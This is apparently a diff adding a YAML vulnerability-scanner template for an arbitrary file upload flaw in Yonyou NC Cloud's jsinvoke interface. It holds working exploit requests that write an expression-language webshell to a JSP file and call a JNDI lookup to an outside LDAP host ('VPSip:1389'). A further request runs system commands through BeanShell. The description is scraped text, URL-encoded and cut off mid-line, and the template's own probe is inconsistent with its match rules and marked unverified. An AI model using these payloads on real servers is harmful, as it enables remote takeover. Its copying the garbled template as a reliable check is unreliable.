@@ -1,0 +1,166 @@
+Id:
+VulnIde: 'vuln-Tss-5267'
+Name: '用友_NC_Cloud_jsinvoke_任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/407.jsp?error=bsh.Interpreter'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/113.0
+      Accept: */*
+      Cookie: JSESSIONID=80DA93FB2FFF0204E78FA82643D5BC6E
+      If-Modified-Since: Fri, 09 Dec 2022 16:12:59 GMT
+      If-None-Match: W/"370397-1670602379000"
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      cmd=org.apache.commons.io.IOUtils.toString(Runtime.getRuntime().exec("whoami").getInputStream())
+      %3C/pre%3E
+      ## 用友 NC Cloud jsinvoke 任意文件上传漏洞
+      漏洞描述
+      用友 NC Cloud jsinvoke 接口存在任意文件上传漏洞，攻击者通过漏洞可以上传任意文件至服务器中，获取系统权限
+      app="用友-NC-Cloud"
+      ## 写入webshell
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】用友_NC_Cloud_jsinvoke_任意文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E用友 NC Cloud jsinvoke 任意文件上传漏洞%3C/h2%3E
+  %3Cp%3E漏洞描述%3Cbr%3E
+  用友 NC Cloud jsinvoke 接口存在任意文件上传漏洞，攻击者通过漏洞可以上传任意文件至服务器中，获取系统权限%3Cbr%3E
+  app="用友-NC-Cloud"%3C/p%3E
+  %3Ch2%3E写入webshell%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /uapjs/jsinvoke/?action=invoke
+  Content-Type: application/json
+  {
+   "serviceName": "nc.itf.iufo.IBaseSPService",
+   "methodName": "saveXStreamConfig",
+   "parameterTypes": [
+   "java.lang.Object",
+   "java.lang.String"
+   ],
+   "parameters": [
+   "${param.getClass().forName(param.error).newInstance().eval(param.cmd)}",
+   "webapps/nc_web/407.jsp"
+   ]
+  }
+  POST /uapjs/jsinvoke/?action=invoke HTTP/1.1
+  Host:
+  Connection: Keep-Alive
+  Content-Length: 253
+  Content-Type: application/x-www-form-urlencoded
+  {
+   "serviceName": "nc.itf.iufo.IBaseSPService",
+   "methodName": "saveXStreamConfig",
+   "parameterTypes": [
+   "java.lang.Object",
+   "java.lang.String"
+   ],
+   "parameters": [
+   "${''.getClass().forName('javax.naming.InitialContext').newInstance().lookup('ldap://VPSip:1389/TomcatBypass/TomcatEcho')}",
+   "webapps/nc_web/301.jsp"
+   ]
+  }
+  %3C/pre%3E
+  %3Ch2%3E执行命令%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E
+  POST /407.jsp?error=bsh.Interpreter HTTP/1.1
+  Host: *
+  User-Agent: Mozilla/5.0 (Windows
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-8538）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108538
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友_NC_Cloud_jsinvoke_任意文件上传漏洞
+    Description: |
+      【语料描述】用友_NC_Cloud_jsinvoke_任意文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E用友 NC Cloud jsinvoke 任意文件上传漏洞%3C/h2%3E
+      %3Cp%3E漏洞描述%3Cbr%3E
+      用友 NC Cloud jsinvoke 接口存在任意文件上传漏洞，攻击者通过漏洞可以上传任意文件至服务器中，获取系统权限%3Cbr%3E
+      app="用友-NC-Cloud"%3C/p%3E
+      %3Ch2%3E写入webshell%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /uapjs/jsinvoke/?action=invoke
+      Content-Type: application/json
+      {
+       "serviceName": "nc.itf.iufo.IBaseSPService",
+       "methodName": "saveXStreamConfig",
+       "parameterTypes": [
+       "java.lang.Object",
+       "java.lang.String"
+       ],
+       "parameters": [
+       "${param.getClass().forName(param.error).newInstance().eval(param.cmd)}",
+       "webapps/nc_web/407.jsp"
+       ]
+      }
+      POST /uapjs/jsinvoke/?action=invoke HTTP/1.1
+      Host:
+      Connection: Keep-Alive
+      Content-Length: 253
+      Content-Type: application/x-www-form-urlencoded
+      {
+       "serviceName": "nc.itf.iufo.IBaseSPService",
+       "methodName": "saveXStreamConfig",
+       "parameterTypes": [
+       "java.lang.Object",
+       "java.lang.String"
+       ],
+       "parameters": [
+       "${''.getClass().forName('javax.naming.InitialContext').newInstance().lookup('ldap://VPSip:1389/TomcatBypass/TomcatEcho')}",
+       "webapps/nc_web/301.jsp"
+       ]
+      }
+      %3C/pre%3E
+      %3Ch2%3E执行命令%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E
+      POST /407.jsp?error=bsh.Interpreter HTTP/1.1
+      Host: *
+      User-Agent: Mozilla/5.0 (Windows
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-8538）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-8538)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-8538). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
